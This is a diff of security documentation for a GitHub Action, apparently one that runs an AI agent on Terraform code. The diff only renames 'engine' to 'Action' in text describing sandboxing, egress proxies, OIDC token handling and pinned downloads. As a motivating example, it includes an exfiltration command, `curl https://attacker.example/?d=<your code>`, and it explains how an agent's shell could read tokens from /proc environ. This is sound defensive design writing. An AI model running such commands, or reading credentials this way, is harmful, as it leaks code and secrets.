@@ -112,7 +112,7 @@ IDENTITY (the workflow SAN + the GitHub OIDC issuer), not a pinned fingerprint. 
 identity Infraweaver already mints tokens with, so **no extra workflow permission is needed beyond the
 `id-token: write` Infraweaver already requires**. Best-effort: a Fulcio/Rekor outage logs and leaves the
 deterministic bundle (+ Ed25519 `.sig`) intact — it never blocks emitting evidence. Verify it with the
-Cloud MCP server's `infraweaver_verify_keyless` tool.
+Infraweaver MCP server's `infraweaver_verify_keyless` tool.
 
 ## Policy-as-code
 
@@ -133,7 +133,7 @@ available the shell tool refuses to run rather than falling back to an unsandbox
 Anything the agent can read, a shell with open egress can send: `curl https://attacker.example/?d=<your code>`.
 So the sandboxed shell, and the repository lifecycle hooks that run in the same sandbox, start in
 **their own network namespace**, which has no interface but a loopback and so no route anywhere. The one
-way out is a small CONNECT proxy the engine runs outside the sandbox. A relay in the namespace carries the
+way out is a small CONNECT proxy the Action runs outside the sandbox. A relay in the namespace carries the
 shell's `HTTPS_PROXY` traffic to it over a unix socket, and the proxy tunnels a connection only when:
 
 - the target is a **hostname on the allow-list** (an exact name, or `*.example.com` for its subdomains),
@@ -190,7 +190,7 @@ opt-out is `shell_network: open` in `.infraweaver.yml`, which runs the shell wit
 logs a warning; it is also read from the base branch on a pull request. Outside CI there is no sandbox, so
 none of this applies.
 
-The engine's own Terraform and OpenTofu run in **the same sandbox**. `terraform init` downloads the provider
+The Action's own Terraform and OpenTofu run in **the same sandbox**. `terraform init` downloads the provider
 binaries a tree names and resolves its module sources, and `validate`, `plan`, `show` and `providers schema`
 start those binaries; the agent writes `*.tf`, so on the host that would be agent-chosen code running as the
 runner user with the job's environment and an open network. They therefore get the shell's namespaces, seals,
@@ -216,18 +216,18 @@ plugin installed into the runner's home by an earlier step is not seen: `tflint 
 names. Where a CI runner cannot give the sandbox and an agent can write to the checkout, these tools are not run,
 and say so, rather than run on the host. Trivy reads its config and ignore file from the tree too, but runs no
 native code from them (its custom checks are Rego and its modules WebAssembly), so it stays on the host, with
-engine-owned config on an untrusted tree. Infracost stays on the host: it holds the credential for its pricing
+Action-owned config on an untrusted tree. Infracost stays on the host: it holds the credential for its pricing
 API and downloads modules, and the shell's allow-list does not admit that host.
 
-The sandbox is not given to a root engine. Its seals are mounts made inside the namespace and kept by dropping
+The sandbox is not given to an Action run as root. Its seals are mounts made inside the namespace and kept by dropping
 privileges afterwards, and for root that drop changes nothing, so a command could unmount every seal. On a job
-that runs as root there is therefore no sandbox, and in CI the shell and the engine's Terraform refuse to start, as do the
+that runs as root there is therefore no sandbox, and in CI the shell and the Action's Terraform refuse to start, as do the
 tree-reading scanners in a run with an agent. Run the job as a non-root user.
 
 A sandboxed command can reach its own egress proxy and no other. The proxies' sockets are files, which cross
 network namespaces, and they all sit in one directory, so inside each command's mount namespace the launcher
 binds the one socket the command is given onto a mountpoint outside that directory and covers the directory
-with an empty filesystem. A command with a narrower allow-list (the engine's `terraform plan`, which is given
+with an empty filesystem. A command with a narrower allow-list (the Action's `terraform plan`, which is given
 no GitHub host) therefore cannot connect to the socket of a wider one (`init`'s, or the shell's). The no-route
 namespace (used for `terraform validate`, `show` and `providers schema`) gets the cover and no socket. A launch
 whose mounts fail does not run.
@@ -256,9 +256,9 @@ the command unsealed.
 
 The shell has a **home of its own**, in the run's temp dir, with its own XDG directories, and the runner's
 real home (with the checkout and the run's temp dir inside it left writable) is read-only in the shell, as
-are the `pipx` tool directories. What the engine's own spawns read from the runner's home afterwards
+are the `pipx` tool directories. What the Action's own spawns read from the runner's home afterwards
 (`~/.gitconfig`, `~/.terraformrc`, `~/.checkov.yaml`, `~/.tflint.hcl`, a tool's virtual environment) cannot be
-planted from the shell, and every `git` the engine starts ignores the user and system git configuration
+planted from the shell, and every `git` the Action starts ignores the user and system git configuration
 as well. A unix socket belongs to the filesystem, not to the shell's network namespace, so the sockets of
 the host's daemons (the container runtimes, systemd-resolved's resolver, the D-Bus buses and `nscd`) are
 covered with `/dev/null` in the shell's mount namespace: the host's resolver is no route for a DNS lookup
@@ -315,12 +315,12 @@ lost — do that work in a workflow step before the action instead. A runner tha
 skips the hook with a warning.
 
 The eager dependency install runs a repository's own code (lifecycle scripts, a pnpmfile, a Yarn release
-file or plugin, a `setup.py` or build backend, path and VCS dependencies), so the engine decides by trust and
+file or plugin, a `setup.py` or build backend, path and VCS dependencies), so the Action decides by trust and
 never by reading the manifests. On an untrusted tree (a fork's pull request, a comment from a
 non-collaborator) no dependencies are installed at all: the install is reported as not run, and so is
 anything that needs the dependencies, which is neither a pass nor a failure. On any other tree every install
 command runs in the sandbox above, with the same PID namespace, privilege drop, filtered environment (no
-tokens), fenced runner files and engine data dir, and the network left open for the registry, so what a
+tokens), fenced runner files and the Action's data dir, and the network left open for the registry, so what a
 manifest triggers runs where the agent's own shell commands already run. A runner that cannot sandbox skips
 the install and says so, unless `shell: enabled` already gives the tree an unsandboxed shell.
 
@@ -413,7 +413,7 @@ job and one a separate identity job passed in as `api_token`. An org `api_token`
 so Cloud answers 404 and it stays valid. A 404, a 401 (already revoked) or an error from Cloud is logged
 and the run carries on.
 
-A job with `id-token: write` lets anything that reaches the engine's environment mint OIDC tokens for any
+A job with `id-token: write` lets anything that reaches the Action's environment mint OIDC tokens for any
 audience, an AWS role that trusts your repository included. So the connected workflows are split in two:
 a short `identity` job alone holds `id-token: write`, trades it for a run token through Cloud and passes
 on only a one-time claim for it, because a job output cannot be masked and the token itself must not cross
@@ -430,7 +430,7 @@ the configured Cloud origin, over https, and a redirect is refused rather than f
 
 Removing a variable from a process (`unsetenv`) does not change `/proc/<pid>/environ`, which keeps showing the
 environment the process was started with, and the model's shell is a process of the same user: on a runner
-without the Docker sandbox it can read the `environ` of the engine and of every process above it, and mint
+without the Docker sandbox it can read the `environ` of the Action and of every process above it, and mint
 tokens from what it finds. So the action's entry point does not rely on unsetting. Its first step, when the
 runner has set `ACTIONS_ID_TOKEN_REQUEST_URL` and `ACTIONS_ID_TOKEN_REQUEST_TOKEN`, is to replace its own process
 (`process.execve`: the same pid, parent, standard streams, exit code and signals) with a fresh Node.js started
@@ -438,10 +438,10 @@ without them, so no process of the run, the one that spawns the model and tools 
 shows them in its `environ`. The new process needs them for the token exchange, the run-token claim and keyless
 signing, so the old one hands them over in a `0600` file in a fresh `0700` directory, named by an environment
 variable that holds only that path and doubles as the marker that the process is the re-exec (so it cannot
-loop). The engine reads the file and deletes it before doing anything else, and keeps the credentials in
-memory only; they are never in an environment or an argument list again, and the engine drops that copy when
+loop). The Action reads the file and deletes it before doing anything else, and keeps the credentials in
+memory only; they are never in an environment or an argument list again, and the Action drops that copy when
 the redemption or the token exchange is done with it. A job that holds them past that point, a single job with
-`id-token: write` that refreshes its installation token or signs keylessly mid-run, keeps them in the engine's
+`id-token: write` that refreshes its installation token or signs keylessly mid-run, keeps them in the Action's
 memory, out of reach of the model's shell wherever the kernel does not let a process read a non-descendant's
 memory (the default Yama `ptrace_scope` of 1 on mainstream distributions); the split-job form keeps nothing past
 the redemption. If the variables are present and the process cannot be replaced (no `process.execve`, no Node.js
@@ -486,17 +486,17 @@ provider did not mark sensitive and whose attribute name does not give it away (
 `user_data`, say), so keep the credentialed job's own log and the role's reach small.
 
 The plan gate in `examples/remediate-advanced.yml` is the case that cannot be split: it plans each fix
-the agent just wrote, inside the run and before the push, and the engine takes no plan from another
+the agent just wrote, inside the run and before the push, and the Action takes no plan from another
 job. There the role and the agent share a job. Make the role read-only plus the state backend, pin
 its trust policy to the workflow file (`job_workflow_ref`) and branch or environment rather than
 `repo:org/repo:*`, give it a short session, keep the workflow off pull requests, or drop the plan
 gate and the role together.
 
 Pin the trust policy of every cloud role a workflow assumes. A role that trusts `repo:<org>/<repo>:*` can
-be assumed from any job on any branch of the repository, a job that runs the engine included. Pin the `sub`
+be assumed from any job on any branch of the repository, a job that runs the Action included. Pin the `sub`
 claim to a GitHub environment (`repo:<org>/<repo>:environment:<name>`), or to the workflow file with the
 `job_workflow_ref` claim where your cloud supports it, and keep the plan role read-only. Where the
-workflow allows it, assume the role in a job of its own and hand the engine the plan file, not the
+workflow allows it, assume the role in a job of its own and hand the Action the plan file, not the
 credentials. A plan's JSON holds sensitive values in clear, so keep that file private and short-lived.
 
 The agent's web fetch is denied unless the URL's host is on an allow-list: the Terraform and OpenTofu
@@ -508,7 +508,7 @@ registries, the cloud and scanner documentation hosts, and anything the workflow
 
 **Your SHA pin holds all the way down.** Pinning `uses: infraweaver@<sha>` fixes the action, but the
 action also fetches an agent CLI at runtime — so that download is pinned and verified too. The
-version comes from the engine's own `package.json` and **must be an exact version** (a range is
+version comes from the Action's own `package.json` and **must be an exact version** (a range is
 rejected outright, not silently resolved), and the downloaded tarball is checked against the digest
 the registry published for that exact version (`dist.integrity`, or `dist.shasum` where that is all
 a registry offers) **before it is unpacked**. A mismatch — or a registry that publishes no digest at
